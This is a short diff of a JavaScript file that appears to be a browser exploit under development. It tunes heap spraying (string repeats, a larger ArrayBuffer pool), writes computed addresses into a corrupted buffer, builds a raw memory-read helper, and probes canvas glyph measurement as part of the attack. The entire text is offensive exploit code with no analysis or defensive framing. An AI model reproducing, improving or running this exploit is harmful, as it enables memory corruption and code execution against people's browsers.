@@ -114,6 +114,13 @@ function run(){
         s2=null;
       }
     }
+    if(!owner){
+      for(var rep3=0; rep3<48 && !owner; rep3++){
+        var s3="D".repeat(852);
+        if(checkB()){ owner=s3; ownerName="REPEAT3"; ownerLen=dv.getUint32(4,true); break; }
+        s3=null;
+      }
+    }
     if(!owner){ plog("X1408S-MISS","last="+hx(u8,0,48)); return; }
     plog("X1408S-STR","name="+ownerName+" len="+ownerLen+" h="+hx(u8,0,40));
     function rawRead(addr, n){
@@ -233,14 +240,14 @@ function run(){
     dv.setBigUint64(0x218, bse+0x2b1ae12n, true);
     dv.setBigUint64(0x228, bse+0x5bc81an, true);
     dv.setUint32(4,L,true); dv.setBigUint64(8,B+20n,true);
-    var keep=new Array(1024);
+    var keep=new Array(2048);
     var trace=[];
     var pages=[1,2,4,5,6,7,8,9,10,11,12,13];
     plog("X1408S-PRE","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16)+" base=0x"+bse.toString(16)+" T=0x"+T.toString(16)+" nCands="+cands.length);
     var kp=0; var hitMark=false;
     for(var fi=0; fi<cands.length; fi++){
       craftT=cands[fi]; craftCap=2; mode=2; newFamilyIn(iw,idoc,"S3_"+fi); pool=[];
-      for(var sj=0; sj<64; sj++){ var sab=new ArrayBuffer(256); new Uint8Array(sab).set(pay); new DataView(sab).setBigUint64(0x20, 0x4B00000000000000n+BigInt(kp), true); keep[kp++]=sab; }
+      for(var sj=0; sj<96; sj++){ var sab=new ArrayBuffer(256); new Uint8Array(sab).set(pay); new DataView(sab).setBigUint64(0x20, 0x4B00000000000000n+BigInt(kp), true); keep[kp++]=sab; }
       var pg=pages[fi%pages.length];
       var cp=pg*256+0x41;
       try{ var w=ctx1.measureText(String.fromCharCode(cp)).width; trace.push(fi+":"+w); }catch(e){ trace.push(fi+":ERR"); }
